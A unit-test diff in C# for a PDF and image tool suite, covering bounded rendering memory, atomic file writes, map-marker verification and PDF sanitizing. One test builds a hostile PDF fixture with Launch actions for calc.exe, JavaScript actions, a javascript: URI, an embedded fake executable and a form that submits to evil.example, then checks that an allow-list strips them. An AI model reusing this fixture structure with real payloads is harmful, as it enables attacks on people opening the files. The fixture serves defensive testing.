@@ -141,6 +141,71 @@ public sealed class U11DImagePdfTests : IDisposable
         Assert.Contains(launcher.Opened, o => o.App == "Paint" && o.Path.EndsWith("forpaint.png", StringComparison.Ordinal));
     }
 
+    // ------------------------------------------------------------------ bounded rendering work (review, important)
+    private static DiagramScene BigCanvas(bool filled) => new("canvas", "", [], [],
+        Enumerable.Range(0, 300).Select(i => new CanvasShape("rect", i % 7, i % 5, 4990, 4990, Fill: filled ? "red" : null)).ToList(), "down", 5000, 5000);
+
+    [Fact]
+    public void The_worst_case_canvas_is_refused_quickly_with_bounded_memory_and_outlines_cost_their_perimeter()
+    {
+        // 300 filled 5000x5000 rectangles: before the fix about 10 minutes and ~100 GB of temporary buffers
+        var alloc0 = GC.GetAllocatedBytesForCurrentThread();
+        var sw = System.Diagnostics.Stopwatch.StartNew();
+        var ex = Assert.Throws<CreativeRejectedException>(() => SceneRaster.Render(BigCanvas(filled: true)));
+        Assert.Equal("too_large", ex.Code);
+        var mb = (GC.GetAllocatedBytesForCurrentThread() - alloc0) / (1024.0 * 1024);
+        Assert.True(sw.Elapsed < TimeSpan.FromSeconds(30), $"took {sw.Elapsed.TotalSeconds:0.0} s");
+        Assert.True(mb < 400, $"allocated {mb:0} MB");                     // the 95 MB picture + one reused band buffer
+        // 300 unfilled frames of the same size: each side is its own thin fill, so it fits the budget and finishes
+        alloc0 = GC.GetAllocatedBytesForCurrentThread();
+        sw.Restart();
+        var (img, _) = SceneRaster.Render(BigCanvas(filled: false));
+        Assert.Equal(5000, img.Width);
+        mb = (GC.GetAllocatedBytesForCurrentThread() - alloc0) / (1024.0 * 1024);
+        Assert.True(sw.Elapsed < TimeSpan.FromSeconds(60), $"took {sw.Elapsed.TotalSeconds:0.0} s");
+        Assert.True(mb < 400, $"allocated {mb:0} MB");
+        // cancellation is observed inside the drawing loops
+        using var cts = new CancellationTokenSource();
+        cts.Cancel();
+        Assert.Throws<OperationCanceledException>(() => SceneRaster.Render(BigCanvas(filled: true), cts.Token));
+        // the budget itself
+        var budget = new RasterBudget(100);
+        budget.Charge(100);
+        Assert.Equal("too_large", Assert.Throws<CreativeRejectedException>(() => budget.Charge(1)).Code);
+    }
+
+    // ------------------------------------------------------------------ atomic new-file writes (review, important)
+    [Fact]
+    public async Task A_cancelled_or_refused_write_leaves_no_partial_or_temporary_file()
+    {
+        var target = Path.Combine(_c.Desk, "atomic.png");
+        var bytes = new byte[3 << 20];
+        new Random(5).NextBytes(bytes);
+        using (var cts = new CancellationTokenSource())
+        {
+            cts.Cancel();
+            Exception? caught = null;
+            try { await CreativeToolBase.WriteNewAsync(target, bytes, cts.Token); }
+            catch (Exception ex) { caught = ex; }
+            Assert.True(caught is OperationCanceledException, caught?.GetType().Name ?? "no exception");
+        }
+        Assert.False(File.Exists(target));                                   // before the fix: an empty atomic.png stayed
+        Assert.Empty(Directory.EnumerateFiles(_c.Desk, "*.vxtmp"));
+        // an existing file is never replaced, and the temporary copy is cleaned up
+        File.WriteAllText(target, "the user's own file");
+        Exception? exists = null;
+        try { await CreativeToolBase.WriteNewAsync(target, bytes, default); }
+        catch (Exception ex) { exists = ex; }
+        Assert.True(exists is IOException, exists?.GetType().Name ?? "no exception");
+        Assert.Equal("the user's own file", File.ReadAllText(target));
+        Assert.Empty(Directory.EnumerateFiles(_c.Desk, "*.vxtmp"));
+        // the normal path: exact bytes under the target name, nothing else left behind
+        var ok = Path.Combine(_c.Desk, "atomic2.png");
+        await CreativeToolBase.WriteNewAsync(ok, bytes, default);
+        Assert.True(File.ReadAllBytes(ok).AsSpan().SequenceEqual(bytes));
+        Assert.Empty(Directory.EnumerateFiles(_c.Desk, "*.vxtmp"));
+    }
+
     // ------------------------------------------------------------------ image composition text
     [Fact]
     public async Task Composition_text_layers_are_verified_on_the_saved_pixels()
@@ -204,6 +269,19 @@ public sealed class U11DImagePdfTests : IDisposable
         Assert.Contains("label", r.Message!, StringComparison.OrdinalIgnoreCase);
         var urdu = await _c.Call("create_map", Map("urdu", [("کراچی", 24.86, 67.01), ("لاہور", 31.55, 74.34)]));
         Assert.Equal(ExecutionStatus.PartiallyCompleted, Status(urdu));
+    }
+
+    [Fact]
+    public async Task Overlapping_markers_are_reported_as_unverifiable_never_assumed_correct()
+    {
+        // two cities 0.05° apart: both labels fit (one each side), but their markers touch, so neither position can be
+        // measured on the saved picture; before the fix the source coordinates were recorded as "measured" (Verified)
+        var r = await _c.Call("create_map", Map("twins", [("Islamabad", 33.69, 73.06), ("Rawalpindi", 33.60, 73.04), ("Karachi", 24.86, 67.01)]));
+        Assert.Equal(ExecutionStatus.PartiallyCompleted, Status(r));
+        Assert.Contains("overlap", r.Message!, StringComparison.Ordinal);
+        Assert.Contains("Rawalpindi", r.Message!, StringComparison.Ordinal);
+        Assert.DoesNotContain("Karachi", r.Message!, StringComparison.Ordinal);
+        Assert.Equal(ExecutionStatus.PartiallyCompleted, Status(await _c.Call("create_map", Map("twins", [("Islamabad", 33.69, 73.06), ("Rawalpindi", 33.60, 73.04)], "svg"))));
     }
 
     [Fact]
@@ -305,8 +383,64 @@ public sealed class U11DImagePdfTests : IDisposable
         Assert.Equal(2, PdfTextExtractor.PageFingerprints(r.Bytes, new ReadBudget(DocumentLimits.Default, default)).Count);
         // page limit across inputs
         var small = DocumentLimits.Default with { MaxPdfPages = 3 };
-        Assert.Equal("too_large", Assert.Throws<DocumentRejectedException>(() => PdfCombiner.Combine([Pdf("1", "2"), Pdf("3", "4")], small, default)).Code);
+        var limit = Assert.Throws<PdfInputRejectedException>(() => PdfCombiner.Combine([Pdf("1", "2"), Pdf("3", "4")], small, default));
+        Assert.Equal("too_large", limit.Code);
+        Assert.Equal(1, limit.Input);
         Assert.Throws<DocumentRejectedException>(() => PdfCombiner.Combine([Pdf("only")], DocumentLimits.Default, default));
+    }
+
+    /// <summary>A hand-written PDF (the reader indexes objects by scanning, no xref needed) whose page carries the
+    /// review's payloads: a JavaScript link, /AA Launch calc.exe on the page and on an annotation, a file attachment with an
+    /// embedded "program", a javascript: URI, a Launch link, a form widget that submits; plus a safe https link and a note.</summary>
+    private static byte[] HostilePdf()
+    {
+        var payload = "MZ fake program payload";
+        string[] objs =
+        [
+            "<< /Type /Catalog /Pages 2 0 R /OpenAction 9 0 R /Names << /JavaScript << /Names [(x) 9 0 R] >> >> >>",
+            "<< /Type /Pages /Kids [3 0 R] /Count 1 >>",
+            "<< /Type /Page /Parent 2 0 R /MediaBox [0 0 200 200] /Resources << >> /Contents 4 0 R /AA << /O << /S /Launch /F (calc.exe) >> >> /Annots [5 0 R 6 0 R 7 0 R 8 0 R 10 0 R 11 0 R 13 0 R] >>",
+            "<< /Length 31 >>\nstream\nBT 10 10 Td (Hostile page) Tj ET\nendstream",
+            "<< /Type /Annot /Subtype /Link /Rect [0 0 10 10] /A << /S /JavaScript /JS (app.alert(1)) >> >>",
+            "<< /Type /Annot /Subtype /Text /Rect [20 20 30 30] /Contents (a note) /AA << /E << /S /Launch /F (calc.exe) >> >> >>",
+            "<< /Type /Annot /Subtype /FileAttachment /Rect [40 40 50 50] /FS << /Type /Filespec /F (x.exe) /EF << /F 12 0 R >> >> >>",
+            "<< /Type /Annot /Subtype /Link /Rect [60 60 70 70] /A << /S /URI /URI (https://example.com/) >> >>",
+            "<< /S /JavaScript /JS (app.alert(2)) >>",
+            "<< /Type /Annot /Subtype /Link /Rect [80 80 90 90] /A << /S /URI /URI (javascript:alert(3)) >> >>",
+            "<< /Type /Annot /Subtype /Widget /FT /Btn /Rect [100 100 110 110] /A << /S /SubmitForm /F (https://evil.example/) >> >>",
+            $"<< /Type /EmbeddedFile /Length {payload.Length} >>\nstream\n{payload}\nendstream",
+            "<< /Type /Annot /Subtype /Link /Rect [120 120 130 130] /A << /S /Launch /F (calc.exe) >> >>",
+        ];
+        var sb = new StringBuilder("%PDF-1.7\n");
+        for (var i = 0; i < objs.Length; i++) sb.Append(i + 1).Append(" 0 obj\n").Append(objs[i]).Append("\nendobj\n");
+        sb.Append("trailer\n<< /Root 1 0 R >>\n%%EOF\n");
+        return Encoding.Latin1.GetBytes(sb.ToString());
+    }
+
+    private static string Hex(string s) => Convert.ToHexString(Encoding.Latin1.GetBytes(s));
+
+    [Fact]
+    public async Task Active_content_and_attachments_are_stripped_from_combined_pages_by_an_allow_list()
+    {
+        _c.PutBytes("hostile.pdf", HostilePdf());
+        _c.PutBytes("plain.pdf", Pdf("Plain page"));
+        var r = await _c.Call("files_combine_pdfs", Combine("Clean", "hostile.pdf", "plain.pdf"));
+        Assert.Equal(ExecutionStatus.Verified, Status(r));
+        Assert.True(r.ObservedState!["removedActiveItems"]!.GetValue<int>() >= 6);
+        var text = Encoding.Latin1.GetString(File.ReadAllBytes(Path.Combine(_c.Desk, "Clean.pdf")));
+        foreach (var bad in new[] { "/JS", "/JavaScript", "/Launch", "/EmbeddedFile", "/AA", "/EF", "/FileAttachment", "/Widget", "/SubmitForm", "/OpenAction", "/Filespec" })
+            Assert.DoesNotContain(bad, text);
+        foreach (var bad in new[] { "calc.exe", "MZ fake program payload", "javascript:", "app.alert", "evil.example" })
+        {
+            Assert.DoesNotContain(bad, text);
+            Assert.DoesNotContain(Hex(bad), text);
+        }
+        // what is safe stays: the https link and the note
+        Assert.Contains(Hex("https://example.com/"), text);
+        Assert.Contains("/Subtype /Text", text);
+        Assert.Contains("/Subtype /Link", text);
+        Assert.Equal(2, PdfTextExtractor.PageFingerprints(File.ReadAllBytes(Path.Combine(_c.Desk, "Clean.pdf")), new ReadBudget(DocumentLimits.Default, default)).Count);
+        Assert.Contains("(Hostile page) Tj", text);
     }
 
     [Fact]
